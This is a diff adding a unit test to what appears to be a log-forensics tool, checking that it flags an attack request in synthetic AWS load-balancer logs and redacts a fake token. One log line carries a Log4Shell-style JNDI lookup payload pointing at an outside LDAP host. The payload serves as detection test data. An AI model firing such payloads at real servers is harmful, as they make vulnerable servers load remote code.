@@ -286,6 +286,22 @@ class Linux(_td.Documents):
         self.assertEqual(rep["timeline"], [])                                   # host local time: nothing on the UTC timeline
         self.assertNotIn("SeCrEtKeY1", repr(rep))
 
+    def test_aws_elb_access_log(self):
+        def alb(ip, target, req, status, actions="forward"):
+            tgt = f"{target}:8080" if target else "-"
+            return (f'https 2026-03-03T10:00:00.123456Z app/shop/0123 {ip}:40000 {tgt} 0.001 0.002 0.000 {status} - 120 3000 "{req}" "Mozilla/5.0" '
+                    f'ECDHE-RSA-AES128-GCM-SHA256 TLSv1.2 arn:aws:elasticloadbalancing:eu-west-1:0:targetgroup/s/a "Root=1" "shop.example.com" "-" 1 '
+                    f'2026-03-03T10:00:00.100000Z "{actions}" "-" "-" "{tgt}" "-" "-" "-"\n')
+        log = (alb("10.0.0.8", "172.16.0.10", "GET https://shop.example.com:443/ HTTP/1.1", 200)
+               + alb("203.0.113.9", None, "GET https://shop.example.com:443/a?q=${jndi:ldap://203.0.113.9/x}&token=SeCrEtTok HTTP/1.1", 403, "waf")).encode()
+        ts, rep = self._go(log)
+        self.assertEqual(ts["e0.classify"]["result"]["result"]["output"]["evidence_type"], "web_access_log")
+        rules = sorted(f["rule"] for f in rep["findings"] if f["rule"])
+        self.assertEqual(rules, ["web_attack_pattern"])
+        self.assertTrue(all(f["explanation"]["catalogued"] for f in rep["findings"] if f["rule"]))
+        self.assertTrue(any(t["kind"] == "web.attack_request" and t["when_utc"].startswith("2026-03-03T10:00:00") for t in rep["timeline"]))
+        self.assertNotIn("SeCrEtTok", repr(rep))
+
     def test_network_connections_snapshot(self):
         import json
 
